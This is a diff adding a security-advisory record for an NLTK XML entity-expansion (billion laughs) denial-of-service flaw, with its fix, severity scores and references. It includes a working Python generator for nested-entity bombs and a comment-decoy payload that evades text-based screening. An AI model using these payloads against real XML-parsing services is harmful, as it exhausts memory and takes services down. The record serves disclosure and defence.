@@ -1,0 +1,142 @@
+advisory_id: GHSA-97qj-x29f-37w7
+datasource_id: github_osv/GHSA-97qj-x29f-37w7
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-97qj-x29f-37w7/GHSA-97qj-x29f-37w7.json
+aliases:
+  - CVE-2026-78681
+summary: |
+  NLTK: Entity-expansion DoS (billion laughs) via remaining raw ElementTree parses
+  Several XML parsing sites in NLTK still used `xml.etree.ElementTree` directly, which honours `<!ENTITY>` declarations in a document's internal DTD subset. A crafted document a few hundred bytes long can expand to megabytes in memory (each nesting level multiplies by ten), a denial-of-service.
+
+  Affected call sites (<= 3.10.2):
+  - `nltk.chunk.named_entity.load_ace_file` — parses ACE annotation XML
+  - `nltk.internals.ElementWrapper` — converts any given string to an Element
+  - `nltk.downloader` — `Package.fromxml`, `Collection.fromxml`, `_find_collections`, `_find_packages`
+
+  libexpat 2.6.0 added an input-amplification cap, but it only engages above an activation threshold (~8 MiB output) and depends on whichever libexpat the interpreter links; builds against older libexpat have no cap at all. External entities are not resolved by ElementTree, so this is a memory-amplification DoS (CWE-776), not XXE/file disclosure.
+
+  This completes the earlier defusedxml adoption that these sites were missed by. Fix routes all of them through a new `nltk.xmlsec` module that refuses entity declarations, preferring `defusedxml` and falling back to a standard-library `xml.parsers.expat` pre-scan when defusedxml is absent.
+
+  ---
+
+  ## Attack demonstration
+
+  Reproducible PoC against a real affected entry point (`nltk.internals.ElementWrapper`). Every number below is captured output, not illustrative.
+
+  ### 1. The amplification (vulnerable path: raw `xml.etree.ElementTree`)
+
+  A payload of a few hundred bytes expands to megabytes in memory. Each nesting level multiplies output by 10 while adding ~56 bytes of input:
+
+  | levels | input bytes | expanded bytes | factor |
+  |--------|-------------|----------------|--------|
+  | 3 | 218 | 10,000 | x45 |
+  | 4 | 274 | 100,000 | x364 |
+  | 5 | 330 | 1,000,000 | x3,030 |
+  | 6 | 386 | (libexpat 2.7.1 cap trips) | - |
+
+  The level-6 cap is **libexpat's**, not NLTK's: it only engages above an ~8 MiB activation threshold, and older libexpat builds (still shipped with many 3.10/3.11 interpreters) have no cap at all. Under the threshold — up to ~1 MB per parse here — expansion always succeeds.
+
+  ```python
+  import xml.etree.ElementTree as ET
+  def bomb(levels):
+      d = "\n".join(f'<!ENTITY e{i} "{("&e%d;"%(i-1))*10}">' for i in range(1, levels+1))
+      return f'<!DOCTYPE d [<!ENTITY e0 "AAAAAAAAAA">{d}]><d>&e{levels};</d>'
+  ET.fromstring(bomb(5))   # -> element whose .text is 1,000,000 chars
+  ```
+
+  ### 2. The patched entry point rejects it
+
+  ```
+  >>> from nltk.internals import ElementWrapper
+  >>> ElementWrapper(bomb(5))
+  EntitiesForbidden: EntitiesForbidden(name='e0', ...)
+  ```
+
+  ### 3. Why a text-based screen is not enough
+
+  An entity declaration can hide behind a decoy `<!DOCTYPE>` in a prolog comment. Raw ElementTree still processes the real declaration and expands; a guard that walks the DOCTYPE text is fooled. The shipped guard re-parses with expat, so it is not:
+
+  ```python
+  evil = '<!-- <!DOCTYPE x [ ] > --><!DOCTYPE d [<!ENTITY a "PPPP...">]><d>&a;</d>'
+  ```
+
+  ```
+  raw ElementTree -> EXPANDS ('PPPPPPPPPPPP...', 40 chars)
+  nltk.xmlsec     -> REJECTED (EntitiesForbidden)
+  ```
+
+  An earlier draft of the fallback that walked the text **was** bypassed by this and 4 similar payloads (decoy DOCTYPE in a PI, stray `]` inside a PI in the internal subset). All five are now regression tests.
+
+  ### 4. Both back ends block it
+
+  `nltk.xmlsec` prefers `defusedxml` and falls back to a stdlib `xml.parsers.expat` pre-scan. Same payloads, defusedxml hidden to force the fallback:
+
+  ```
+  stdlib fallback | billion-laughs               -> REJECTED (EntitiesForbidden)
+  stdlib fallback | comment-decoy differential   -> REJECTED (EntitiesForbidden)
+  ```
+
+  Environment: python 3.13.7, libexpat 2.7.1. Confirmed identical amplification on python 3.10 (NLTK's floor).
+impacted_packages:
+  - purl: pkg:pypi/nltk
+    affected_versions: vers:pypi/<=3.10.2
+    fixed_versions: vers:pypi/3.10.3
+    affected_packages:
+      - pkg:pypi/nltk@3.10.2
+    fixed_packages:
+      - pkg:pypi/nltk@3.10.3
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/nltk/nltk
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/nltk/nltk
+        commit: e91789c9a043296ad04912ce171c22776d45963b
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '8.7'
+    scoring_system: cvssv4
+    scoring_elements: CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/09/GHSA-97qj-x29f-37w7/GHSA-97qj-x29f-37w7.json
+  - score: HIGH
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-776
+references:
+  - url: https://github.com/nltk/nltk
+    reference_type:
+    reference_id:
+  - url: https://github.com/nltk/nltk/commit/e91789c9a043296ad04912ce171c22776d45963b
+    reference_type:
+    reference_id:
+  - url: https://github.com/nltk/nltk/releases/tag/v3.10.3
+    reference_type:
+    reference_id:
+  - url: https://github.com/nltk/nltk/security/advisories/GHSA-97qj-x29f-37w7
+    reference_type:
+    reference_id:
+  - url: https://github.com/pypa/advisory-database/tree/main/vulns/nltk/PYSEC-2026-3748.yaml
+    reference_type:
+    reference_id:
+  - url: https://www.vulncheck.com/advisories/nltk-before-entity-expansion-dos-via-elementtree
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-78681
+    reference_type:
+    reference_id: CVE-2026-78681
+exploits: []
+status: Published
+date_published: '2026-09-08 16:42:18+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '7.8'
+  risk_score: '3.9'
